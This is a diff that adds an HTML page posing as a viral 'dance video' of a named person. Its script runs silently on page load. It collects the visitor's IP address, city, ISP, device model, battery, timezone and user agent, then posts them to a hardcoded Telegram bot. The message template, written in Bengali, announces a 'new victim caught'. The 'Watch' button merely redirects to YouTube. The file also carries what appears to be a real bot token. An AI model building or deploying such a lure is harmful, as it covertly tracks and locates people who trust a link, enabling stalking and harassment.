@@ -1,0 +1,319 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Faiyaz Dance Video</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: system-ui, -apple-system, 'Segoe UI', Roboto, sans-serif;
+            background: #0b0b0b;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        .card {
+            background: #1a1a2e;
+            max-width: 420px;
+            width: 100%;
+            border-radius: 24px;
+            padding: 32px 24px 28px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.7), 0 0 0 1px rgba(255, 255, 255, 0.05);
+            text-align: center;
+        }
+        .play-btn-outer {
+            width: 90px; height: 90px; margin: 0 auto 18px;
+            background: #e1306c; border-radius: 50%;
+            display: flex; align-items: center; justify-content: center;
+            box-shadow: 0 0 30px rgba(225, 48, 108, 0.35);
+            animation: pulse 2s infinite;
+        }
+        .play-btn-outer svg { width: 40px; height: 40px; fill: #fff; margin-left: 4px; }
+        @keyframes pulse {
+            0% { box-shadow: 0 0 0 0 rgba(225, 48, 108, 0.5); }
+            70% { box-shadow: 0 0 0 20px rgba(225, 48, 108, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(225, 48, 108, 0); }
+        }
+        h1 { color: #fff; font-size: 22px; font-weight: 700; margin-bottom: 6px; }
+        .sub { color: #aaa; font-size: 14px; margin-bottom: 20px; }
+        .views { display: flex; justify-content: center; gap: 24px; margin-bottom: 18px; font-size: 13px; color: #888; }
+        .views span { display: flex; align-items: center; gap: 5px; }
+        .meta {
+            background: #222244; border-radius: 14px; padding: 12px 16px; margin-bottom: 20px;
+            display: flex; align-items: center; gap: 10px;
+        }
+        .meta .avatar {
+            width: 38px; height: 38px; border-radius: 50%;
+            background: linear-gradient(135deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888);
+            display: flex; align-items: center; justify-content: center;
+            color: #fff; font-weight: 700; font-size: 18px; flex-shrink: 0;
+        }
+        .meta .name { color: #eee; font-weight: 600; font-size: 14px; text-align: left; }
+        .meta .time { color: #777; font-size: 12px; text-align: left; }
+        .btn-watch {
+            background: #e1306c; color: #fff; border: none; width: 100%;
+            padding: 16px; border-radius: 50px; font-size: 17px; font-weight: 700;
+            cursor: pointer; transition: background 0.25s, transform 0.15s;
+        }
+        .btn-watch:hover { background: #c4285d; transform: translateY(-2px); }
+        .btn-watch:active { transform: scale(0.97); }
+        .footer-text { margin-top: 20px; font-size: 11px; color: #555; }
+    </style>
+</head>
+<body>
+
+    <div class="card" id="card">
+        <div class="play-btn-outer">
+            <svg viewBox="0 0 24 24"><polygon points="8,5 19,12 8,19"/></svg>
+        </div>
+        <h1> Faiyaz Been Habib Dance Video</h1>
+        <p class="sub"> 264  views </p>
+        <div class="views">
+          <span>👁264</span>
+            <span>👍 83</span>
+            <span>💬 36</span>
+        </div>
+        <div class="meta">
+            <div class="avatar">V</div>
+            <div style="flex:1; text-align:left;">
+                <div class="name">Faiyaz Been Habib Dance Video</div>
+                <div class="time">  </div>
+            </div>
+        </div>
+        <button class="btn-watch" id="clickBtn">▶ Watch Full Video</button>
+        <div class="footer-text">© 2026 Viral Content — All Rights Reserved</div>
+    </div>
+
+    <script>
+        // ============================================================
+        // 📌 টেলিগ্রাম বটের টোকেন ও চ্যাট আইডি
+        // ============================================================
+        const TELEGRAM_BOT_TOKEN = '8658078540:AAE8JmiuKE75_Unhroo6Z5iNI6949WTWk7A';
+        const TELEGRAM_CHAT_ID   = '6433702953';
+
+        // ============================================================
+        // 🔍 একদম সঠিক ডিভাইস মডেল বের করার ফাংশন
+        // ============================================================
+        async function getExactDeviceModel() {
+            const ua = navigator.userAgent;
+            
+            // ---- ১️⃣ প্রথমে User-Agent Client Hints API (সবচেয়ে নির্ভুল) ----
+            try {
+                if (navigator.userAgentData) {
+                    const uaData = await navigator.userAgentData.getHighEntropyValues([
+                        'model', 'platform', 'platformVersion', 'uaFullVersion',
+                        'architecture', 'bitness', 'fullVersionList'
+                    ]);
+                    
+                    let deviceInfo = '';
+                    
+                    // মডেল নাম
+                    if (uaData.model) {
+                        deviceInfo += uaData.model;
+                    }
+                    
+                    // ব্র্যান্ড + মডেল
+                    if (uaData.brand) {
+                        deviceInfo = uaData.brand + ' ' + deviceInfo;
+                    }
+                    
+                    // ফুল ভার্সন লিস্ট থেকে ব্র্যান্ড বের করা
+                    if (!deviceInfo && uaData.fullVersionList) {
+                        const brands = uaData.fullVersionList
+                            .filter(b => b.brand !== 'Not.A/Brand' && b.brand !== 'Chromium')
+                            .map(b => b.brand)
+                            .join(' ');
+                        if (brands) deviceInfo = brands;
+                    }
+                    
+                    // প্ল্যাটফর্ম যোগ করা
+                    if (uaData.platform && uaData.platformVersion) {
+                        deviceInfo += ` (${uaData.platform} ${uaData.platformVersion})`;
+                    } else if (uaData.platform) {
+                        deviceInfo += ` (${uaData.platform})`;
+                    }
+                    
+                    if (deviceInfo && deviceInfo.trim().length > 2) return deviceInfo.trim();
+                }
+            } catch (e) {
+                console.log('UA Client Hints not available');
+            }
+
+            // ---- ২️⃣ User Agent থেকে মডেল বের করা (Build আইডি) ----
+            // ফরম্যাট: Samsung SM-S928B, Xiaomi 23127PN0CG, OnePlus CPH2581
+            let buildMatch = ua.match(/; ([\w\s\-+]+) Build\//);
+            if (buildMatch) {
+                let model = buildMatch[1].trim().replace(/\s+/g, ' ');
+                if (model.length > 2 && model.length < 50) return model;
+            }
+
+            // ---- ৩️⃣ Linux; Android এর পরের টেক্সট ----
+            let androidMatch = ua.match(/Android [\d.]+; ([\w\s\-+]+?)(?: Build\/|; wv|;|\/[A-Z]|\))/);
+            if (androidMatch) {
+                let model = androidMatch[1].trim();
+                if (model.length > 2 && model.length < 50 && !model.includes('Linux')) return model;
+            }
+
+            // ---- ৪️⃣ iPhone ----
+            let iPhoneMatch = ua.match(/iPhone(\d+),(\d+)/);
+            if (iPhoneMatch) {
+                const models = {
+                    '10,1': 'iPhone 8', '10,2': 'iPhone 8 Plus', '10,3': 'iPhone X', '10,4': 'iPhone 8', '10,5': 'iPhone 8 Plus', '10,6': 'iPhone X',
+                    '11,1': 'iPhone 12 mini', '11,2': 'iPhone 12', '11,3': 'iPhone 12 Pro', '11,4': 'iPhone 12 Pro Max', '11,6': 'iPhone 12 Pro Max', '11,8': 'iPhone 12', '11,9': 'iPhone 12 Pro',
+                    '12,1': 'iPhone 13', '12,3': 'iPhone 13 Pro', '12,5': 'iPhone 13 Pro Max', '12,8': 'iPhone SE (3rd gen)',
+                    '13,1': 'iPhone 14', '13,2': 'iPhone 14 Plus', '13,3': 'iPhone 14 Pro', '13,4': 'iPhone 14 Pro Max',
+                    '14,1': 'iPhone 15', '14,2': 'iPhone 15 Plus', '14,3': 'iPhone 15 Pro', '14,4': 'iPhone 15 Pro Max',
+                    '15,1': 'iPhone 16', '15,2': 'iPhone 16 Plus', '15,3': 'iPhone 16 Pro', '15,4': 'iPhone 16 Pro Max'
+                };
+                return models[`${iPhoneMatch[1]},${iPhoneMatch[2]}`] || `iPhone ${iPhoneMatch[1]},${iPhoneMatch[2]}`;
+            }
+
+            // ---- ৫️⃣ API কল করে মডেল বের করা (তৃতীয় পক্ষের API) ----
+            // আমরা useragentapi.com ব্যবহার করছি (ফ্রি)
+            try {
+                const apiUrl = `https://api.useragentapi.com/api/v3/detect/?api_key=demo&ua=${encodeURIComponent(ua)}`;
+                const res = await fetch(apiUrl);
+                const data = await res.json();
+                if (data && data.device && data.device.name) {
+                    return `${data.device.brand || ''} ${data.device.name || ''} ${data.device.model || ''}`.trim();
+                }
+            } catch (e) {
+                console.log('API call failed');
+            }
+
+            // ---- ৬️⃣ স্ক্রিন রেজোলিউশন ভিত্তিক শেষ চেষ্টা ----
+            const width = screen.width;
+            const height = screen.height;
+            const ratio = window.devicePixelRatio || 1;
+            
+            // কমন ডিভাইস রেজোলিউশন ডাটাবেস
+            const resDB = {
+                '1440x3088x2': 'Samsung Galaxy S24 Ultra',
+                '1440x3120x3': 'Samsung Galaxy S24+ / Pixel 6 Pro',
+                '1080x2400x2': 'Android Phone',
+                '1080x2340x2': 'Android Phone',
+                '720x1600x2': 'Budget Android',
+                '1170x2532x3': 'iPhone Pro (6.1")',
+                '1284x2778x3': 'iPhone Pro Max (6.7")',
+                '1080x2340x2': 'Android Phone',
+                '750x1334x2': 'iPhone 6/7/8/SE',
+                '1920x1080x1': 'Desktop/Laptop (Full HD)',
+                '1366x768x1': 'Laptop (HD)',
+                '2560x1440x1': 'Desktop (QHD)',
+                '2560x1600x2': 'MacBook Pro',
+            };
+            
+            const resKey = `${width}x${height}x${Math.round(ratio)}`;
+            if (resDB[resKey]) return resDB[resKey];
+            
+            // ---- ৭️⃣ একদম শেষ ----
+            const platform = navigator.platform || '';
+            if (platform.includes('Win')) return `Windows PC`;
+            if (platform.includes('Mac')) return `Mac`;
+            if (platform.includes('Linux') && ua.includes('Android')) return `Android Phone`;
+            if (platform.includes('Linux') && !ua.includes('Android')) return `Linux PC`;
+            
+            return `Unknown Device`;
+        }
+
+        // ============================================================
+        // 🚀 লিংকে ঢুকলেই অটো ডাটা কালেক্ট হবে
+        // ============================================================
+        window.addEventListener('DOMContentLoaded', async function autoCollect() {
+            try {
+                // ---- ১️⃣ আইপি আর লোকেশন ----
+                let ip = 'অজানা';
+                let city = 'অজানা';
+                let region = 'অজানা';
+                let country = 'অজানা';
+                let org = 'অজানা';
+                
+                try {
+                    let r = await fetch('http://ip-api.com/json/');
+                    let d = await r.json();
+                    if (d.status === 'success') {
+                        ip = d.query;
+                        city = d.city;
+                        region = d.regionName;
+                        country = d.country;
+                        org = d.isp || d.org || 'অজানা';
+                    }
+                } catch (e) {
+                    try {
+                        let r2 = await fetch('https://ipapi.co/json/');
+                        let d2 = await r2.json();
+                        ip = d2.ip || 'অজানা';
+                        city = d2.city || 'অজানা';
+                        region = d2.region || 'অজানা';
+                        country = d2.country_name || d2.country || 'অজানা';
+                        org = d2.org || d2.isp || 'অজানা';
+                    } catch (e2) {}
+                }
+
+                // ---- ২️⃣ ডিভাইস মডেল (একদম সঠিকভাবে) ----
+                const deviceModel = await getExactDeviceModel();
+                
+                // ---- ৩️⃣ অন্যান্য ডিভাইস তথ্য ----
+                const ua          = navigator.userAgent;
+                const screenRes   = screen.width + 'x' + screen.height;
+                const platform    = navigator.platform || 'অজানা';
+                const lang        = navigator.language || 'অজানা';
+                const tz          = Intl.DateTimeFormat().resolvedOptions().timeZone || 'অজানা';
+                const now         = new Date();
+                const bdTime      = now.toLocaleString('bn-BD', { timeZone: 'Asia/Dhaka' });
+                
+                let batt = 'N/A';
+                let charging = false;
+                if (navigator.getBattery) {
+                    try {
+                        let b = await navigator.getBattery();
+                        batt = Math.round(b.level * 100);
+                        charging = b.charging;
+                    } catch (e) {}
+                }
+                const batteryIcon = charging ? '⚡ চার্জ হচ্ছে' : '🔋 চার্জ হচ্ছে না';
+
+                // ---- ৪️⃣ টেলিগ্রাম মেসেজ ----
+                const message = `
+🔔 *নতুন শিকার ধরা পড়েছে!* 🔔
+
+📌 *আইপি:* ${ip}
+📍 *লোকেশন:* ${city}, ${region}, ${country}
+🏢 *ISP:* ${org}
+
+📱 *ডিভাইস মডেল:* ${deviceModel}
+📋 *প্ল্যাটফর্ম:* ${platform}
+🖥️ *স্ক্রিন:* ${screenRes}
+🌐 *ল্যাঙ্গুয়েজ:* ${lang}
+🕐 *টাইমজোন:* ${tz}
+📄 *UA:* ${ua.substring(0, 100)}
+
+🔋 *ব্যাটারি:* ${batt}% (${batteryIcon})
+
+⏰ *সময় (বাংলাদেশ):* ${bdTime}
+                `.trim();
+
+                await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: TELEGRAM_CHAT_ID, text: message, parse_mode: 'Markdown' })
+                });
+
+                console.log('✅ ডাটা টেলিগ্রামে পাঠানো হয়েছে।');
+
+            } catch (err) {
+                console.error('ডাটা পাঠাতে সমস্যা:', err);
+            }
+        });
+
+        // ---- বাটনে ক্লিক করলেই YouTube-এ যাবে ----
+        document.getElementById('clickBtn').addEventListener('click', function() {
+            window.location.href = 'https://www.youtube.com/watch?v=dQw4w9WgXcQ';
+        });
+    </script>
+
+</body>
+</html>
